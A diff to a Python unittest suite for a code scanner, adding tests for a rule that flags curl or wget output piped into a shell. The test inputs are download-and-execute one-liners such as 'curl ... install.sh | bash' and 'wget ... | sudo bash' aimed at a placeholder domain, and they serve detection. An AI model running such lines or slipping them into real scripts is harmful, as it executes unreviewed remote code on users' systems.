@@ -187,6 +187,51 @@ class Suite(unittest.TestCase):
         (self.project / "large.sh").write_bytes(b"a" * (bg.MAX_FILE_BYTES + 1))
         self.assertEqual(self.scan(["large.sh"])["files"][0]["reason"], "file_limit")
 
+    def test_remote_pipe_to_shell_detected(self):
+        # G9: curl/wget piped straight into a shell interpreter.
+        for raw in (
+            b"curl -fsSL https://example.invalid/install.sh | bash\n",
+            b"curl https://example.invalid/setup.sh | sh\n",
+            b"wget -qO- https://example.invalid/setup.sh | sudo bash\n",
+            b"curl -sSL https://example.invalid/i.sh | /bin/sh\n",
+            b"curl -fsSL https://example.invalid/i.sh | /usr/bin/bash -s\n",
+        ):
+            findings = bg.inspect_source(raw)["findings"]
+            self.assertEqual([f["rule_id"] for f in findings], ["code.remote_pipe_to_shell_candidate"])
+            self.assertEqual(findings[0]["classification"], "candidate_requires_review")
+            self.assertEqual(findings[0]["matches"], 1)
+
+    def test_remote_pipe_to_shell_negatives(self):
+        # Piped to a non-shell tool, no pipe at all, or a non-downloader pipe:
+        # none of these is the download-and-execute pattern this rule covers.
+        for raw in (
+            b"curl https://example.invalid/data.json | jq .\n",
+            b"curl -O https://example.invalid/file.tar.gz\n",
+            b"wget https://example.invalid/file.zip\n",
+            b"echo synthetic | sh\n",
+            b"curl https://example.invalid/install.sh | grep install\n",
+        ):
+            self.assertEqual(bg.inspect_source(raw)["findings"], [])
+
+    def test_remote_pipe_to_shell_in_shell_script(self):
+        (self.project / "installer.sh").write_text(
+            "#!/bin/sh\ncurl -fsSL https://example.invalid/install.sh | bash\n")
+        report = self.scan(["installer.sh"])
+        self.assertTrue(report["complete"])
+        self.assertEqual(report["candidate_findings"], 1)
+        self.assertEqual(report["files"][0]["findings"][0]["rule_id"],
+                         "code.remote_pipe_to_shell_candidate")
+
+    def test_remote_pipe_to_shell_malformed_not_processed(self):
+        for raw in (b"\xff", b"a\x00b"):
+            with self.assertRaises(bg.BoundaryError):
+                bg.inspect_source(b"curl https://example.invalid/i.sh | bash\n" + raw)
+
+    def test_remote_pipe_to_shell_size_cap(self):
+        (self.project / "big.sh").write_bytes(
+            b"curl https://example.invalid/i.sh | bash\n" + b"a" * bg.MAX_FILE_BYTES)
+        self.assertEqual(self.scan(["big.sh"])["files"][0]["reason"], "file_limit")
+
     def test_missing_file_error_is_fixed_and_redacted(self):
         report = self.scan(["private-name.py"])
         self.assertFalse(report["complete"])
@@ -649,6 +694,12 @@ class Corpus(unittest.TestCase):
         self.assertEqual(result["overall"]["recall"], 1.0)
         for rule_id, metrics in result["per_rule"].items():
             with self.subTest(rule=rule_id):
+                if rule_id == "code.remote_pipe_to_shell_candidate":
+                    # Corpus v1 predates the G9 rule: no fixture exercises it,
+                    # so its per-rule rates are undefined until corpus v2 (G10).
+                    self.assertIsNone(metrics["precision"])
+                    self.assertIsNone(metrics["recall"])
+                    continue
                 self.assertEqual(metrics["precision"], 1.0)
                 self.assertEqual(metrics["recall"], 1.0)
         self.assertEqual([gap["id"] for gap in result["known_gaps"]],
